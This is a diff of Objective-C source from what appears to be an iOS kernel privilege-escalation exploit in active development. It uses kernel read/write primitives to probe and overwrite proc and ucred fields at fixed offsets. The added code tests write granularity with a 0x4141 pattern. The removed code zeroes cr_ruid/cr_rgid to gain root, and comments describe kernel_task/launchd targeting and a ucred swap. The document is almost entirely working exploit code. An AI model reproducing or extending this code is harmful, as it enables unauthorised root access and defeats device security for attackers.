@@ -1646,46 +1646,51 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v94: B1b RE-ENABLED — discriminant test: write to proc comm field
-    // (heap, cold) at two alignments to separate alignment vs field hypothesis.
-    // proc+0x560 = 16-aligned (proven v78,v88), proc+0x558 = 8 mod 16.
+    // v95: B1b — granularity test. Write a known non-zero value to
+    // proc+0x550 (16-aligned, cold), then read back BOTH +0x550 and +0x558.
+    // If +0x558 changed from baseline, the F2-B write is 16 bytes wide
+    // and 8-mod-16 fields become reachable via their aligned neighbor.
     BOOL heapWriteOK = NO;
-    BOOL heap558OK = NO;
+    BOOL granularity16 = NO;
+    uint64_t baseline550 = 0xDEAD;
+    uint64_t baseline558 = 0xDEAD;
     if (p && krw_is_f2b_available()) {
-        // Test 1: proc+0x560 (16-aligned, comm field continuation)
+        // Read baselines BEFORE the write
+        krw_kreadbuf(p + 0x550, &baseline550, sizeof(baseline550));
+        krw_kreadbuf(p + 0x558, &baseline558, sizeof(baseline558));
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC FIRE560 addr=%#llx (comm+8, 16-aligned)", p + 0x560]];
-        int h1 = krw_kwrite64_f2b(p + 0x560, 0);
-        [self writeRunLog:[NSString stringWithFormat:@"B1b_SYNC W560 status=%d", h1]];
-        if (h1 == 0) {
-            uint64_t readback560 = 0xDEAD;
-            krw_kreadbuf(p + 0x560, &readback560, sizeof(readback560));
-            heapWriteOK = (readback560 == 0);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"B1b_SYNC V560 read=%#llx match=%d", readback560, heapWriteOK ? 1 : 0]];
-        }
+            @"B1b_SYNC BASELINE550 addr=%#llx val=%#llx", p + 0x550, baseline550]];
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B1b_SYNC BASELINE558 addr=%#llx val=%#llx", p + 0x558, baseline558]];
 
-        // Test 2: proc+0x558 (8 mod 16, comm field start)
+        // Write a distinctive non-zero pattern to proc+0x550 (16-aligned)
+        uint64_t pattern = 0x4141414141414141ULL;
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC FIRE558 addr=%#llx (comm, 8 mod 16)", p + 0x558]];
-        int h2 = krw_kwrite64_f2b(p + 0x558, 0);
-        [self writeRunLog:[NSString stringWithFormat:@"B1b_SYNC W558 status=%d", h2]];
-        if (h2 == 0) {
-            uint64_t readback558 = 0xDEAD;
-            krw_kreadbuf(p + 0x558, &readback558, sizeof(readback558));
-            heap558OK = (readback558 == 0);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"B1b_SYNC V558 read=%#llx match=%d", readback558, heap558OK ? 1 : 0]];
-        }
+            @"B1b_SYNC FIRE550 addr=%#llx val=%#llx (16-aligned, cold)", p + 0x550, pattern]];
+        int ws = krw_kwrite64_f2b(p + 0x550, pattern);
+        [self writeRunLog:[NSString stringWithFormat:@"B1b_SYNC W550 status=%d", ws]];
 
+        // Read back both qwords
+        uint64_t after550 = 0xDEAD;
+        uint64_t after558 = 0xDEAD;
+        krw_kreadbuf(p + 0x550, &after550, sizeof(after550));
+        krw_kreadbuf(p + 0x558, &after558, sizeof(after558));
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC DONE heap560=%d heap558=%d", heapWriteOK ? 1 : 0, heap558OK ? 1 : 0]];
+            @"B1b_SYNC AFTER550 val=%#llx (expect %#llx)", after550, pattern]];
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B1b_SYNC AFTER558 val=%#llx (baseline was %#llx)", after558, baseline558]];
+
+        heapWriteOK = (after550 == pattern);
+        granularity16 = (after558 != baseline558);
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B1b_SYNC DONE write550=%d granularity16=%d",
+            heapWriteOK ? 1 : 0, granularity16 ? 1 : 0]];
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b heap560=%d heap558=%d proc=%#llx (v94: discriminant)",
-        heapWriteOK ? 1 : 0, heap558OK ? 1 : 0, p]];
+        @"B1b write550=%d gran16=%d proc=%#llx (v95: granularity)",
+        heapWriteOK ? 1 : 0, granularity16 ? 1 : 0, p]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
     uint64_t targetProcRo = 0;
@@ -1714,49 +1719,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
     // v65: no bulk session to end — kread64 path, no KBULK
 
-    // B3: Escalation — zero ucred+0x20 (cr_ruid/cr_rgid, 16-aligned).
-    // v93: ucred+0x18 (8 mod 16) killed in v92, same as proc+0x18 in v91.
-    // Hypothesis: F2-B requires 16-byte alignment. ucred+0x20 is 16-aligned
-    // and holds cr_ruid=501/cr_rgid=4 — zeroing gives euid=0 (effective root).
+    // v95: B3 SKIPPED — no escalation write this run.
+    // Purpose: measure granularity only. Avoids device reboot.
     BOOL escalated = NO;
     int writeStatus = KRWStatusInvalidArgument;
     BOOL socketActive = krw_is_socket_carrier_active();
     BOOL f2bReady = krw_is_f2b_available();
     [self writeRunLog:[NSString stringWithFormat:
-        @"B3_SYNC PLAN ucred=%#llx f2b=%d (v93: zero ucred+0x20 only, 16-aligned)",
-        myUcred, f2bReady ? 1 : 0]];
-    if ([self chainLooksLikeKernelPointer:myUcred] && f2bReady) {
-        // Verify ucred+0x20 holds ruid=501 before writing
-        uint64_t preRuidRgid = 0;
-        krw_kreadbuf(myUcred + 0x20, &preRuidRgid, sizeof(preRuidRgid));
-        [self writeRunLog:[NSString stringWithFormat:
-            @"B3_SYNC PRE ucred+0x20=%#llx (expect ruid=0x1f5)",
-            preRuidRgid]];
-
-        // Zero ucred+0x20 (cr_ruid, cr_rgid) — single F2-B write
-        [self writeRunLog:[NSString stringWithFormat:
-            @"B3_SYNC FIRE addr=%#llx (cr_ruid/cr_rgid, 16-aligned)", myUcred + 0x20]];
-        writeStatus = krw_kwrite64_f2b(myUcred + 0x20, 0);
-        [self writeRunLog:[NSString stringWithFormat:
-            @"B3_SYNC WRITE status=%d", writeStatus]];
-
-        uint32_t newUID = (uint32_t)getuid();
-        uint32_t newEUID = (uint32_t)geteuid();
-        uint32_t newGID = (uint32_t)getgid();
-        uint32_t newEGID = (uint32_t)getegid();
-        escalated = (newEUID == 0);
-        fprintf(stderr, "INTEGRAL B3: uid=%u euid=%u gid=%u egid=%u root=%d\n",
-            newUID, newEUID, newGID, newEGID, escalated ? 1 : 0);
-        [self writeRunLog:[NSString stringWithFormat:
-            @"B3_SYNC RESULT uid=%u euid=%u gid=%u egid=%u ROOT=%d",
-            newUID, newEUID, newGID, newEGID, escalated ? 1 : 0]];
-        [self append:[NSString stringWithFormat:
-            @"B3 uid=%u euid=%u gid=%u egid=%u ROOT=%d (v93: ucred+0x20)",
-            newUID, newEUID, newGID, newEGID, escalated ? 1 : 0]];
-    } else {
-        [self writeRunLog:@"B3_SYNC SKIP no ucred or no f2b"];
-        [self append:@"B3 SKIP no valid ucred or f2b not available"];
-    }
+        @"B3_SYNC SKIP v95 granularity-only run (no escalation write)"]];
+    [self append:@"B3 SKIP (v95: granularity test only, no escalation)"];
 
     // B3b: ucred swap — write target's ucred pointer into our proc_ro+0x30.
     // v77: prefer F2-B (no monotonic constraint) over kmax64 (only increases).
